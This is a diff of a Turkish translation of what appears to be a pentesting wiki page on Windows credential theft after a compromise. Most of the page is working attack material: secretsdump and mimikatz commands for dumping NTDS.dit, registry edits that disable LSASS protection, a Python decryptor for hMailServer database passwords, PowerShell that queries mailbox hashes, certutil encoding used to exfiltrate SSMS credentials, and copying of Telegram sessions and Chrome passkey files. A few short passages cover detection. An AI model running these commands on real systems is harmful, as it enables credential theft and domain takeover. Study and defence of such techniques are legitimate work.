+**ntds.dit** dosyasını kopyalamak için [**birim gölge kopyası**](#stealing-sam-and-system) yöntemini de kullanabilirsiniz. **SYSTEM dosyasının** da bir kopyasına ihtiyacınız olacağını unutmayın (yine [**kayıt defterinden dökümünü alın veya birim gölge kopyası**](#stealing-sam-and-system) yöntemini kullanın).
 
-### **NTDS.dit dosyasından hash'leri çıkarma**
+### <span class="translation-source-anchor" id="extracting-hashes-from-ntdsdit"></span>**NTDS.dit'ten hash'leri çıkarma**
 
-**NTDS.dit** ve **SYSTEM** dosyalarını **elde ettikten** sonra, hash'leri **çıkarmak** için _secretsdump.py_ gibi araçları kullanabilirsiniz:
+**NTDS.dit** ve **SYSTEM** dosyalarını **edindikten** sonra, hash'leri **çıkarmak** için _secretsdump.py_ gibi araçları kullanabilirsiniz:
 
 ```bash
 secretsdump.py LOCAL -ntds ntds.dit -system SYSTEM -outputfile credentials.txt
 ```
 
-Bunları geçerli bir domain admin kullanıcısı kullanarak otomatik olarak da **çıkarabilirsiniz**:
+Geçerli bir etki alanı yöneticisi kullanıcısıyla **hash'leri otomatik olarak** da çıkarabilirsiniz:
 
 ```
 secretsdump.py -just-dc-ntlm <DOMAIN>/<USER>@<DOMAIN_CONTROLLER>
 ```
 
-**Büyük NTDS.dit dosyaları** için dosyanın [gosecretsdump](https://github.com/c-sto/gosecretsdump) kullanılarak çıkarılması önerilir.
+**Büyük NTDS.dit dosyaları** için gosecretsdump kullanarak çıkarmanız önerilir: [gosecretsdump](https://github.com/c-sto/gosecretsdump).
 
 Son olarak, **metasploit modülünü** de kullanabilirsiniz: _post/windows/gather/credentials/domain_hashdump_ veya **mimikatz** `lsadump::lsa /inject`
 
-### **NTDS.dit dosyasından domain nesnelerini SQLite veritabanına çıkarma**
+### <span class="translation-source-anchor" id="extracting-domain-objects-from-ntdsdit-to-an-sqlite-database"></span>**Etki alanı nesnelerini NTDS.dit'ten bir SQLite veritabanına çıkarma**
 
-NTDS nesneleri, [ntdsdotsqlite](https://github.com/almandin/ntdsdotsqlite) ile SQLite veritabanına çıkarılabilir. Ham NTDS.dit dosyası zaten elde edilmişse, daha fazla bilgi çıkarmak için yalnızca secret'lar değil, nesnelerin tamamı ve öznitelikleri de çıkarılır.
+NTDS nesneleri [ntdsdotsqlite](https://github.com/almandin/ntdsdotsqlite) ile bir SQLite veritabanına çıkarılabilir. Yalnızca gizli bilgiler değil, ham NTDS.dit dosyası zaten alındığında daha fazla bilgi çıkarmak için tüm nesneler ve öznitelikleri de çıkarılır.
 
 ```
 ntdsdotsqlite ntds.dit -o ntds.sqlite --system SYSTEM.hive
 ```
 
-`SYSTEM` hive isteğe bağlıdır ancak sırların şifresini çözmeyi sağlar (NT ve LM hash'leri, açık metin parolalar, Kerberos veya trust anahtarları gibi ek kimlik bilgileri, NT ve LM parola geçmişleri). Diğer bilgilerin yanı sıra şu veriler çıkarılır: hash'leriyle birlikte kullanıcı ve makine hesapları, UAC flag'leri, son oturum açma ve parola değiştirme zaman damgaları, hesap açıklamaları, adlar, UPN, SPN, gruplar ve özyinelemeli üyelikler, organizasyon birimleri ağacı ve üyelik, trust türü, yönü ve öznitelikleriyle birlikte güvenilen domain'ler...
+`SYSTEM` kayıt kovanı isteğe bağlıdır, ancak gizli bilgilerin (NT ve LM hash'leri, düz metin parolalar, Kerberos veya güven anahtarları gibi ek kimlik bilgileri, NT ve LM parola geçmişleri) şifresini çözmeye olanak tanır. Diğer bilgilerin yanı sıra şu veriler çıkarılır: hash'leriyle birlikte kullanıcı ve makine hesapları, UAC bayrakları, son oturum açma ve parola değiştirme zaman damgaları, hesap açıklamaları, adlar, UPN, SPN, gruplar ve özyinelemeli üyelikler, organizasyon birimlerinin ağacı ve üyelikleri, türleri, yönleri ve öznitelikleriyle birlikte güvenilen etki alanları...
 
 ## Lazagne
 
-Binary'yi [buradan](https://github.com/AlessandroZ/LaZagne/releases) indirin. Bu binary'yi çeşitli yazılımlardan kimlik bilgilerini çıkarmak için kullanabilirsiniz.
+İkili dosyayı [buradan](https://github.com/AlessandroZ/LaZagne/releases) indirin. Bu ikili dosyayla çeşitli yazılımlardan kimlik bilgilerini çıkarabilirsiniz.
 
 ```
 lazagne.exe all
 ```
 
-## SAM ve LSASS'ten kimlik bilgilerini çıkarmaya yönelik diğer araçlar
+## <span class="translation-source-anchor" id="other-tools-for-extracting-credentials-from-sam-and-lsass"></span>SAM ve LSASS'ten kimlik bilgilerini çıkarmaya yönelik diğer araçlar
 
-### Windows credentials Editor (WCE)
+### <span class="translation-source-anchor" id="windows-credentials-editor-wce"></span>Windows Kimlik Bilgileri Düzenleyicisi (WCE)
 
-Bu araç, bellekten kimlik bilgilerini çıkarmak için kullanılabilir. Şuradan indirin: [http://www.ampliasecurity.com/research/windows-credentials-editor/](http://www.ampliasecurity.com/research/windows-credentials-editor/)
+Bu araç, bellekten kimlik bilgilerini çıkarmak için kullanılabilir. Şuradan indirin: [http://www.ampliasecurity.com/research/windows-credentials-editor/](https://www.ampliasecurity.com/research/windows-credentials-editor/)
 
 ### fgdump
 
@@ -345,7 +345,7 @@ fgdump.exe
 
 ### PwDump
 
-SAM dosyasından kimlik bilgilerini çıkar
+SAM dosyasından kimlik bilgilerini çıkarın
 
 ```
 You can find this binary inside Kali, just do: locate pwdump.exe
@@ -355,15 +355,15 @@ type outpwdump
 
 ### PwDump7
 
-Buradan indirin:[ http://www.tarasco.org/security/pwdump_7](http://www.tarasco.org/security/pwdump_7) ve **çalıştırmanız** yeterli; parolalar çıkarılacaktır.
+Şuradan indirin:[ http://www.tarasco.org/security/pwdump_7](http://www.tarasco.org/security/pwdump_7) ve yalnızca **çalıştırın** ; parolalar çıkarılacaktır.
 
-## Boşta kalan RDP oturumlarını inceleme ve güvenlik denetimlerini zayıflatma
+## <span class="translation-source-anchor" id="mining-idle-rdp-sessions-and-weakening-security-controls"></span>Boştaki RDP oturumlarını inceleme ve güvenlik denetimlerini zayıflatma
 
-Ink Dragon’ın FinalDraft RAT’i, teknikleri her red-teamer için kullanışlı olan bir `DumpRDPHistory` tasker’ı içerir:<sup>[[3]](#references)</sup>
+Ink Dragon’ın FinalDraft RAT’inde, teknikleri her kırmızı takım uzmanının işine yarayacak bir `DumpRDPHistory` görev modülü bulunur:<sup>[[3]](#references)</sup>
 
-### DumpRDPHistory tarzı telemetri toplama
+### <span class="translation-source-anchor" id="dumprdphistory-style-telemetry-collection"></span>DumpRDPHistory tarzı telemetri toplama
 
-* **Giden RDP hedefleri** – `HKU\<SID>\SOFTWARE\Microsoft\Terminal Server Client\Servers\*` konumundaki her kullanıcı hive’ını ayrıştırın. Her alt anahtar sunucu adını, `UsernameHint` değerini ve son yazma zaman damgasını saklar. FinalDraft’ın mantığını PowerShell ile uygulayabilirsiniz:
+* **Giden RDP hedefleri** – `HKU\<SID>\SOFTWARE\Microsoft\Terminal Server Client\Servers\*` konumundaki her kullanıcı kovanını ayrıştırın. Her alt anahtar sunucu adını, `UsernameHint` değerini ve son yazma zaman damgasını saklar. FinalDraft mantığını PowerShell ile taklit edebilirsiniz:
 
   ```powershell
   Get-ChildItem HKU:\ | Where-Object { $_.Name -match "S-1-5-21" } | ForEach-Object {
@@ -376,7 +376,7 @@ Ink Dragon’ın FinalDraft RAT’i, teknikleri her red-teamer için kullanışl
   }
   ```
 
-* **Gelen RDP kanıtları** – makineyi kimin yönettiğini belirlemek için `Microsoft-Windows-TerminalServices-LocalSessionManager/Operational` günlüğünde **21** (başarılı oturum açma) ve **25** (bağlantının kesilmesi) Event ID'lerini sorgulayın:
+* **Gelen RDP kanıtları** – kimin bilgisayarı yönettiğini belirlemek için `Microsoft-Windows-TerminalServices-LocalSessionManager/Operational` günlüğünde **21** (başarılı oturum açma) ve **25** (bağlantı kesilmesi) Olay Kimliklerini sorgulayın:
 
   ```powershell
   Get-WinEvent -LogName "Microsoft-Windows-TerminalServices-LocalSessionManager/Operational" \
@@ -384,11 +384,11 @@ Ink Dragon’ın FinalDraft RAT’i, teknikleri her red-teamer için kullanışl
     | Select-Object TimeCreated,@{n='User';e={$_.Properties[1].Value}},@{n='IP';e={$_.Properties[2].Value}}
   ```
 
-Hangi Domain Admin'ın düzenli olarak bağlandığını öğrendikten sonra, bağlantısı **kesilmiş** oturumu hâlâ mevcutken LSASS'ı (LalsDumper/Mimikatz ile) dump edin. CredSSP + NTLM fallback, doğrulayıcılarını ve token'larını LSASS'ta bırakır; bunlar daha sonra SMB/WinRM üzerinden yeniden oynatılarak `NTDS.dit` alınabilir veya domain controller'larda kalıcılık sağlanabilir.
+Hangi Etki Alanı Yöneticisinin düzenli olarak bağlandığını öğrendikten sonra, **bağlantısı kesilmiş** oturumu hâlâ mevcutken LSASS dökümünü alın (LalsDumper/Mimikatz ile). CredSSP + NTLM geri dönüş mekanizması, doğrulayıcılarını ve belirteçlerini LSASS’te bırakır; bunlar daha sonra SMB/WinRM üzerinden yeniden oynatılarak `NTDS.dit` alınabilir veya etki alanı denetleyicilerinde kalıcılık sağlanabilir.
 
-### FinalDraft'ın hedeflediği Registry düşürmeleri
+### <span class="translation-source-anchor" id="registry-downgrades-targeted-by-finaldraft"></span>FinalDraft’ın hedef aldığı Kayıt Defteri ayarlarını düşürme yöntemleri
 
-Aynı implant, credential hırsızlığını kolaylaştırmak için çeşitli registry key'lerini de değiştirir:<sup>[[3]](#references)</sup>
+Aynı implant, kimlik bilgilerini çalmayı kolaylaştırmak için çeşitli Kayıt Defteri anahtarlarını da değiştirir:<sup>[[3]](#references)</sup>
 
 ```cmd
 reg add HKLM\SYSTEM\CurrentControlSet\Control\Lsa /v DisableRestrictedAdmin /t REG_DWORD /d 1 /f
@@ -397,18 +397,18 @@ reg add HKLM\SYSTEM\CurrentControlSet\Control\Lsa /v DSRMAdminLogonBehavior /t R
 reg add HKLM\SYSTEM\CurrentControlSet\Control\Lsa /v RunAsPPL /t REG_DWORD /d 0 /f
 ```
 
-* `DisableRestrictedAdmin=1`, gelen RDP bağlantıları için Restricted Admin'i devre dışı bırakır; bu mod üzerinden pass-the-hash'i **etkinleştirmez**. Değeri `0` olarak ayarlamak hedefte Restricted Admin kullanımına izin verir; ancak istemcinin `/RestrictedAdmin` isteğinde bulunması veya Restricted Admin'i zorunlu kılan bir ilke kullanması gerekir.<sup>[[14]](#references)</sup> Tek başına bir hash, uzaktan yönetici hakları sağlamaz; bkz. [RDP kimlik doğrulama ön koşulları](../../network-services-pentesting/pentesting-rdp.md).<sup>[[15]](#references)</sup>
-* `LocalAccountTokenFilterPolicy=1`, UAC token filtrelemesini devre dışı bırakarak yerel yöneticilere ağ üzerinden kısıtlanmamış token'lar verir.
-* `DSRMAdminLogonBehavior=2`, DC çevrimiçiyken DSRM yöneticisinin oturum açmasına izin vererek saldırganlara yerleşik, yüksek ayrıcalıklı başka bir hesap sağlar.
-* `RunAsPPL=0`, LSASS PPL korumalarını kaldırır ve LalsDumper gibi dump araçlarının belleğe erişmesini kolaylaştırır.
+* `DisableRestrictedAdmin=1`, gelen RDP bağlantıları için Restricted Admin’i devre dışı bırakır; bu, o kipte karma değerinin geçirilmesini **etkinleştirmez** . Değerin `0` olarak ayarlanması hedefte Restricted Admin’e izin verir; ancak istemcinin `/RestrictedAdmin` isteğinde bulunması veya Restricted Admin’i zorunlu kılan bir ilke kullanması gerekir.<sup>[[14]](#references)</sup> Tek başına bir karma, uzaktan yönetici hakları sağlamaz; bkz. [RDP kimlik doğrulama önkoşulları](../../network-services-pentesting/pentesting-rdp.md).<sup>[[15]](#references)</sup>
+* `LocalAccountTokenFilterPolicy=1`, UAC belirteç filtrelemesini devre dışı bırakarak yerel yöneticilerin ağ üzerinden kısıtlanmamış belirteçler almasını sağlar.
+* `DSRMAdminLogonBehavior=2`, DSRM yöneticisinin etki alanı denetleyicisi çevrimiçiyken oturum açmasına izin vererek saldırganlara yerleşik, yüksek ayrıcalıklı başka bir hesap sağlar.
+* `RunAsPPL=0`, LSASS PPL korumalarını kaldırır ve LalsDumper gibi döküm araçlarının belleğe erişmesini kolaylaştırır.
 
-## hMailServer yapılandırma kimlik bilgileri (sistem ele geçirildikten sonra)
+## <span class="translation-source-anchor" id="hmailserver-configuration-credentials-post-compromise"></span>hMailServer yapılandırma kimlik bilgileri (sisteme sızma sonrasında)
 
-Kurulum düzenine göre tam olarak şu yapılandırma dosyalarını kontrol edin: `C:\Program Files\hMailServer\Bin\hMailServer.ini`, `C:\Program Files (x86)\hMailServer\Bin\hMailServer.ini` ve `C:\ProgramData\hMailServer\hMailServer.ini`. Okunabilir ve boş olmayan bir `[Security] AdministratorPassword=` değeri, hMailServer yönetici parolası hash'idir; Windows Administrator parolasına kanıt oluşturmaz. Bu kimlik bilgisi ele geçirilirse, herhangi bir Windows hesabına geçiş için parola tekrarının ve oturum açma haklarının bağımsız olarak doğrulanması gerekir.
+Kurulum düzenine göre tam yapılandırma dosyalarını kontrol edin: `C:\Program Files\hMailServer\Bin\hMailServer.ini`, `C:\Program Files (x86)\hMailServer\Bin\hMailServer.ini` ve `C:\ProgramData\hMailServer\hMailServer.ini`. Okunabilir ve boş olmayan bir `[Security] AdministratorPassword=` değeri, hMailServer yönetici parolası karmasıdır; Windows Administrator parolasının kanıtı değildir. Bu kimlik bilgisi ele geçirilirse, Windows hesabına geçiş için parolanın tekrar kullanıldığının ve oturum açma haklarının bağımsız olarak doğrulanması gerekir.
 
-SQL CE veritabanı kullanan kurulumlarda, INI dosyasındaki ayrı `[Database] Password=` değeri veritabanını korur. Eski kurulumlarda bu değer, statik `THIS_KEY_IS_NOT_SECRET` anahtarı ve 4 baytlık sözcük endian değişimleri kullanılarak Blowfish ile şifrelenir. INI dosyasındaki hex string'i şu Python koduyla kullanın:<sup>[[2]](#references)</sup>
+SQL CE veritabanı kullanan kurulumlarda, INI dosyasındaki ayrı `[Database] Password=` değeri veritabanını korur. Eski kurulumlarda bu değer, statik `THIS_KEY_IS_NOT_SECRET` anahtarı ve 4 baytlık sözcük endian sırası değişimleriyle Blowfish kullanılarak şifrelenir. INI dosyasındaki onaltılık dizgeyi şu Python kod parçacığında kullanın:<sup>[[2]](#references)</sup>
 
-Önce mevcut hesabın hem INI dosyasını hem de ona karşılık gelen SQL CE `.sdf` veritabanını okuyabildiğini doğrulayın. INI parolası veritabanını korur; veritabanında saklanan posta kutusu hesabı hash'lerinden ayrıdır. Kullanımdaki bir veritabanını incelemek veya yükseltmek için canlı dosyayı değil, bir **kopyasını** kullanın.
+Önce mevcut hesabın **hem INI dosyasını hem de karşılık gelen SQL CE `.sdf` veritabanını** okuyabildiğini doğrulayın. INI parolası veritabanını korur; veritabanında saklanan posta kutusu hesabı karmalarından ayrıdır. Kullanımdaki bir veritabanını inceleyecek veya yükseltecekseniz, canlı dosyayı değil **bir kopyasını** kullanın.
 
 ```python
 from Crypto.Cipher import Blowfish
@@ -423,7 +423,7 @@ plain = swap4(Blowfish.new(key, Blowfish.MODE_ECB).decrypt(swap4(enc))).rstrip(b
 print(plain.decode())
 ```
 
-Açık metin parolayla, dosya kilitlerini önlemek için SQL CE veritabanını kopyalayın, 32 bit sağlayıcıyı yükleyin ve hash'leri sorgulamadan önce gerekirse yükseltin:
+Açık metin parolayla, dosya kilitlerini önlemek için SQL CE veritabanını kopyalayın, 32 bit sağlayıcıyı yükleyin ve karmaları sorgulamadan önce gerekirse yükseltin:
 
 ```powershell
 Copy-Item "C:\Program Files (x86)\hMailServer\Database\hMailServer.sdf" C:\Windows\Temp\
@@ -434,44 +434,44 @@ $conn = New-Object System.Data.SqlServerCe.SqlCeConnection("Data Source=C:\Windo
 $cmd = $conn.CreateCommand(); $cmd.CommandText = "SELECT accountaddress,accountpassword FROM hm_accounts"; $cmd.ExecuteReader()
 ```
 
-`accountpassword` sütunu hMailServer hash biçimini kullanır (hashcat mode `1421`). Kırılmış bir posta kutusu parolası, yalnızca bu parola yerel/domain hesabında yeniden kullanılıyorsa ve bu hesabın gerekli uzaktan oturum açma hakları varsa Windows kullanıcısına pivot sağlar.
+`accountpassword` sütunu, hMailServer karma biçimini kullanır (hashcat modu `1421`). Kırılmış bir posta kutusu parolası, ancak yerel/etki alanı hesabında tekrar kullanılıyorsa ve bu hesap gerekli uzak oturum açma haklarına sahipse Windows kullanıcısına geçiş sağlar.
 
-## LSA Logon Callback Interception (LsaApLogonUserEx2)
+## <span class="translation-source-anchor" id="lsa-logon-callback-interception-lsaaplogonuserex2"></span>LSA Oturum Açma Geri Çağrısının Araya Girilerek Yakalanması (LsaApLogonUserEx2)
 
-Bazı araçlar, LSA oturum açma callback'i `LsaApLogonUserEx2`'yi keserek **plaintext logon passwords** yakalar. Amaç, kimlik bilgilerinin hash'lenmeden önce, **oturum açma sırasında** yakalanması ve ardından diske yazılması veya operatöre döndürülmesi için kimlik doğrulama paketi callback'ini hook'lamak ya da sarmalamaktır. Bu genellikle LSA'ya enjekte olan veya LSA'ya kaydolan bir yardımcı araçla uygulanır; ardından her başarılı etkileşimli/ağ oturumu açma olayını kullanıcı adı, domain ve parolayla kaydeder.<sup>[[1]](#references)</sup>
+Bazı araçlar, LSA oturum açma geri çağrısı `LsaApLogonUserEx2` araya girerek **düz metin oturum açma parolalarını** yakalar. Bu yöntemde, kimlik bilgilerinin (karma oluşturulmadan önce) **oturum açma sırasında** yakalanması, ardından diske yazılması veya operatöre döndürülmesi için kimlik doğrulama paketi geri çağrısı kancalanır ya da sarmalanır. Bu genellikle LSA'ya enjekte olan veya LSA'ya kaydolan bir yardımcı araçla uygulanır; araç ardından her başarılı etkileşimli/ağ oturumu açma olayını kullanıcı adı, etki alanı ve parolayla birlikte kaydeder.<sup>[[1]](#references)</sup>
 
-Operasyonel notlar:
-- Yardımcı aracı kimlik doğrulama yoluna yüklemek için yerel admin/SYSTEM gerekir.
-- Yakalanan kimlik bilgileri yalnızca oturum açma gerçekleştiğinde görünür (hook'a bağlı olarak etkileşimli, RDP, service veya ağ oturumu açma).
+İşleyişe ilişkin notlar:
+- Yardımcı aracı kimlik doğrulama yoluna yüklemek için yerel yönetici/SYSTEM ayrıcalıkları gerekir.
+- Yakalanan kimlik bilgileri yalnızca bir oturum açma gerçekleştiğinde görünür (kancaya bağlı olarak etkileşimli, RDP, hizmet veya ağ oturumu açma).
 
-## SSMS Kayıtlı Bağlantı Kimlik Bilgileri (sqlstudio.bin)
+## <span class="translation-source-anchor" id="ssms-saved-connection-credentials-sqlstudiobin"></span>SSMS Kaydedilmiş Bağlantı Kimlik Bilgileri (sqlstudio.bin)
 
-SQL Server Management Studio (SSMS), kayıtlı bağlantı bilgilerini kullanıcı başına bir `sqlstudio.bin` dosyasında saklar. Özel dump araçları dosyayı ayrıştırarak kayıtlı SQL kimlik bilgilerini kurtarabilir. Yalnızca komut çıktısı döndüren shell'lerde dosya çoğunlukla Base64 olarak kodlanıp stdout'a yazdırılarak dışarı aktarılır.<sup>[[1]](#references)</sup>
+SQL Server Management Studio (SSMS), kaydedilmiş bağlantı bilgilerini kullanıcı başına bir `sqlstudio.bin` dosyasında saklar. Özel döküm araçları dosyayı ayrıştırıp kaydedilmiş SQL kimlik bilgilerini kurtarabilir. Yalnızca komut çıktısı döndüren kabuklarda dosya çoğunlukla Base64 olarak kodlanıp stdout'a yazdırılarak dışarı aktarılır.<sup>[[1]](#references)</sup>
 
 ```cmd
 certutil -encode sqlstudio.bin sqlstudio.b64
 type sqlstudio.b64
 ```
 
-Operatör tarafında dosyayı yeniden oluşturun ve kimlik bilgilerini kurtarmak için dumper'ı yerel olarak çalıştırın:
+Operatör tarafında dosyayı yeniden oluşturun ve kimlik bilgilerini kurtarmak için döküm aracını yerel olarak çalıştırın:
 
 ```bash
 base64 -d sqlstudio.b64 > sqlstudio.bin
 ```
 
-## Chrome DevTools Protocol üzerinden tarayıcı oturumu ve çerez hırsızlığı
+## <span class="translation-source-anchor" id="browser-session-and-cookie-theft-via-chrome-devtools-protocol"></span>Chrome DevTools Protokolü aracılığıyla tarayıcı oturumu ve çerez hırsızlığı
 
 {{#ref}}
 ../../linux-hardening/software-information/electron-cef-chromium-debugger-abuse.md#enabling-cdp-inside-a-live-chromium-process
 {{#endref}}
 
-## Telegram Desktop `tdata` oturumu hırsızlığı
+## <span class="translation-source-anchor" id="telegram-desktop-tdata-session-theft"></span>Telegram Desktop `tdata` oturumunun çalınması
 
-Telegram Desktop, yetkilendirme ve hesap durumunu **`tdata`** dizininde tutar. Kopyalanan bir oturum, yetkilendirme geçerli olduğu sürece hesap parolası olmadan kimlik doğrulamak için uyumlu araçlarla yüklenebilir; yerel veri şifrelemesi etkinse oturumu çalan kişinin ayrıca geçiş koduna da ihtiyacı vardır. Ardından kimliği doğrulanmış bir oturum; kimlik verilerini, iletişim ve üyelik meta verilerini, mesajları ve indirilebilir medyayı açığa çıkarabilir.<sup>[[10]](#references)</sup>
+Telegram Desktop, yetkilendirme ve hesap durumunu **`tdata`** dizininde saklar. Kopyalanan bir oturum, yetkilendirme geçerliliğini koruduğu sürece hesap parolası olmadan kimlik doğrulamak için uyumlu araçlarla yüklenebilir; yerel veri şifrelemesi etkinse hırsızın ayrıca geçiş koduna da ihtiyacı vardır. Kimliği doğrulanmış bir oturum; kimlik verilerini, sohbet ve üyelik meta verilerini, mesajları ve indirilebilir medyayı açığa çıkarabilir.<sup>[[10]](#references)</sup>
 
-### Bulma ve edinme
+### <span class="translation-source-anchor" id="discovery-and-acquisition"></span>Keşif ve edinme
 
-Hem yüklü hem de taşınabilir kurulumlardaki konumları arayın; Microsoft Store paket adları değişkenlik gösterir, bu nedenle `TelegramMessenge` içeren paket dizinlerini listeleyin ve `LocalCache\Roaming` alt dizinlerini inceleyin.<sup>[[10]](#references)</sup>
+Hem kurulu hem de taşınabilir düzenleri arayın; Microsoft Store paket adları değişiklik gösterdiğinden `TelegramMessenge` içeren paket dizinlerini listeleyip `LocalCache\Roaming` alt ağaçlarını inceleyin.<sup>[[10]](#references)</sup>
 
 ```powershell
 # Standard Telegram Desktop installation
@@ -486,36 +486,36 @@ Get-ChildItem "$env:LOCALAPPDATA\Packages" -Directory |
 Get-ChildItem C:\ -Recurse -Directory -Filter tdata -ErrorAction SilentlyContinue
 ```
 
-Sıradan okuma işlemleri başarısız olursa ve süreç belirteci `SeBackupPrivilege` ayrıcalığını **zaten içeriyor ve etkinleştirmişse**, backup-aware erişim bir alternatif sunar; ayrıcalığı kazandırmaz veya süreci yükseltmez. `CreateFileW`, `FILE_FLAG_BACKUP_SEMANTICS` ile yedekleme/geri yükleme semantiği isteyebilir ve gerekli belirteç ayrıcalıkları mevcutsa dosya güvenlik denetimlerini geçersiz kılabilir; ancak bu bayrak tek başına uyumsuz bir paylaşım kilidini aşmaz.<sup>[[10]](#references)[[11]](#references)</sup>
+Sıradan okuma işlemleri başarısız olursa ve işlem belirtecinde **zaten bulunan ve etkin olan** `SeBackupPrivilege` varsa, yedekleme duyarlı erişim bir alternatif sunar; bu yöntem ayrıcalığı edinmez veya işlemi yükseltmez. Gerekli belirteç ayrıcalıkları mevcutsa, `CreateFileW` ile `FILE_FLAG_BACKUP_SEMANTICS` yedekleme/geri yükleme semantiğini isteyebilir ve dosya güvenlik denetimlerini geçersiz kılabilir; ancak bu bayrak tek başına uyumsuz bir paylaşım kilidini aşamaz.<sup>[[10]](#references)[[11]](#references)</sup>
 
-Kullanımda kilitli dosyalar için bir **Volume Shadow Copy** oluşturun/okuyun; ACL nedeniyle erişilemeyen dosyalar için `robocopy /B`, yedekleme modunu kullanır ve dosya ile dizin ACL’lerini geçersiz kılar.<sup>[[10]](#references)[[12]](#references)</sup>
+Kullanımda kilitli dosyalar için bir **Volume Shadow Copy** oluşturun/okuyun; ACL nedeniyle erişilemeyen dosyalar için `robocopy /B` yedekleme modunu kullanır ve dosya ile dizin ACL'lerini geçersiz kılar.<sup>[[10]](#references)[[12]](#references)</sup>
 
 ```cmd
 whoami /priv
 robocopy "%APPDATA%\Telegram Desktop\tdata" "C:\Temp\tdata" /E /B
 ```
 
-Bant genişliğine dikkat eden bir implant önce yalnızca dosya yolu envanterini gönderebilir, C2’den bir snapshot tanımlayıcısı ile önceden depolanmış dosya yollarını alabilir ve yalnızca eksik dosyaları yükleyebilir. Bu nedenle, recursive `tdata` enumerasyonunun ardından yapılan küçük ve artımlı aktarımlar bile oturum hırsızlığının başarılı olduğunu gösterebilir.<sup>[[10]](#references)</sup>
+Bant genişliğini gözeten bir implant önce yalnızca dosya yolu envanterini gönderebilir, C2'den bir anlık görüntü tanımlayıcısı ile hâlihazırda depolanmış yolları alabilir ve yalnızca eksik dosyaları yükleyebilir. Bu nedenle, özyinelemeli `tdata` listelemesinin ardından yapılan küçük artımlı aktarımlar da oturum hırsızlığının başarılı olduğunu gösterebilir.<sup>[[10]](#references)</sup>
 
-### Tespit ve kontrol altına alma
+### <span class="translation-source-anchor" id="detection-and-containment"></span>Tespit ve kontrol altına alma
 
-Telegram dışı bir process tarafından `tdata`'ya recursive erişimi; `SeBackupPrivilege` etkinleştirilmesi, backup-semantics dosya açma işlemleri, VSS etkinliği veya `/B` kullanan bir `robocopy.exe` child process'iyle ilişkilendirin. Ayrıca hem `%APPDATA%` hem de `%LOCALAPPDATA%\Packages` dizinlerinin hızla enumerate edilmesini ve ardından aynı process'ten dışarıya bağlantılar kurulmasını araştırın. İhlalden sonra, tanımadığınız oturumları sonlandırmak için **Settings → Devices** (veya **Privacy & Security → Active Sessions**) bölümünü kullanın; yalnızca two-step verification'ı etkinleştirmek, daha önce çalınmış bir yetkilendirmeyi iptal etmez.<sup>[[10]](#references)[[13]](#references)</sup>
+Telegram dışı bir işlemin `tdata` dizinine özyinelemeli erişimini; `SeBackupPrivilege` etkinleştirilmesi, yedekleme semantiğiyle dosya açma işlemleri, VSS etkinliği veya `/B` kullanan bir alt `robocopy.exe` süreciyle ilişkilendirin. Ayrıca, hem `%APPDATA%` hem de `%LOCALAPPDATA%\Packages` dizinlerinin hızla taranmasını ve ardından aynı işlemden giden bağlantılar kurulmasını araştırın. Ele geçirilme sonrasında, tanımadığınız oturumları sonlandırmak için **Ayarlar → Cihazlar** (veya **Gizlilik ve Güvenlik → Etkin Oturumlar**) bölümünü kullanın; yalnızca iki aşamalı doğrulamayı etkinleştirmek, daha önce çalınmış bir yetkilendirmeyi iptal etmez.<sup>[[10]](#references)[[13]](#references)</sup>
 
-## Windows'ta Chrome'dan Passkeys / WebAuthn kimlik bilgisi hırsızlığı
+## <span class="translation-source-anchor" id="passkeys--webauthn-credential-theft-from-chrome-on-windows"></span>Windows'ta Chrome'dan Passkey / WebAuthn kimlik bilgisi hırsızlığı
 
-**Chrome + Google Password Manager ile senkronize edilmiş passkeys** kullanan bir Windows ana makinesinde **victim user** olarak code execution elde edilirse, **admin/SYSTEM olmadan bile** passkeys ilgi çekici bir post-exploitation hedefi hâline gelir.<sup>[[4]](#references)</sup>
+**Google Password Manager ile eşitlenen passkey'leri kullanan Chrome** yüklü bir Windows makinesinde **kurban kullanıcı** olarak kod yürütme elde edilirse, **yönetici/SYSTEM yetkisi olmadan bile** passkey'ler sömürü sonrası için ilgi çekici bir hedef hâline gelir.<sup>[[4]](#references)</sup>
 
-### İlgi çekici yerel artifacts
+### <span class="translation-source-anchor" id="interesting-local-artifacts"></span>İlgi çekici yerel izler
 
 ```text
 %LocalAppData%\Google\Chrome\User Data\<Profile>\Sync Data\LevelDB
 %LocalAppData%\Google\Chrome\User Data\<Profile>\passkey_enclave_state
 ```
 
-- **`Sync Data\LevelDB`**, protobuf ile kodlanmış **`WebauthnCredentialSpecifics`** kayıtlarını depolar. Aynı kullanıcı bağlamında çalışan bir işlem, eşitlenen passkey'lerin **RP ID** değerini, **kullanıcı adını**, **credential ID** değerini ve şifrelenmiş özel anahtar materyalini listeleyebilir.<sup>[[5]](#references)</sup>
-- **`passkey_enclave_state`**, **`wrapped_identity_private_key`** gibi yerel cihaz kaydı durumunu ve eşitlenen kimlik bilgilerini kurtarmak için kullanılan sarılmış gizli bilgiyi depolar.<sup>[[4]](#references)</sup>
+- **`Sync Data\LevelDB`** , protobuf ile kodlanmış **`WebauthnCredentialSpecifics`** kayıtlarını saklar. Aynı kullanıcıya ait bir işlem, eşitlenmiş passkey'ler için **RP kimliğini**, **kullanıcı adını**, **kimlik bilgisi kimliğini** ve şifrelenmiş özel anahtar materyalini listeleyebilir.<sup>[[5]](#references)</sup>
+- **`passkey_enclave_state`** , **`wrapped_identity_private_key`** gibi yerel cihaz kaydı durumunu ve eşitlenmiş kimlik bilgilerini kurtarmak için kullanılan sarılmış gizli anahtarı saklar.<sup>[[4]](#references)</sup>
 
-Hızlı triyaj:
+Hızlı ön değerlendirme:
 
 ```powershell
 Get-ChildItem "$env:LOCALAPPDATA\Google\Chrome\User Data" -Recurse -Force |
@@ -523,9 +523,9 @@ Get-ChildItem "$env:LOCALAPPDATA\Google\Chrome\User Data" -Recurse -Force |
   Select-Object FullName, Length, LastWriteTime
 ```
 
-### TPM'ye bağlı key blob'ları yine de yerel imzalama oracle'ı olarak kötüye kullanılabilir
+### <span class="translation-source-anchor" id="tpm-bound-key-blobs-can-still-be-abused-as-a-local-signing-oracle"></span>TPM'ye bağlı anahtar blob'ları yine de yerel imzalama oracle'ı olarak kötüye kullanılabilir
 
-Tarayıcı, TPM destekli bir kimlik key'ini **`NCRYPT_OPAQUE_KEY_BLOB`** olarak dışa aktarır ve bu blob'u kullanıcı tarafından erişilebilir bir durumda saklarsa, malware'in ham private key'i çıkarması **gerekmez**. Blob'u aynı makinede yeniden içe aktarabilir ve yerel TPM'den saldırganın kontrolündeki verileri imzalamasını isteyebilir:<sup>[[4]](#references)[[6]](#references)</sup>
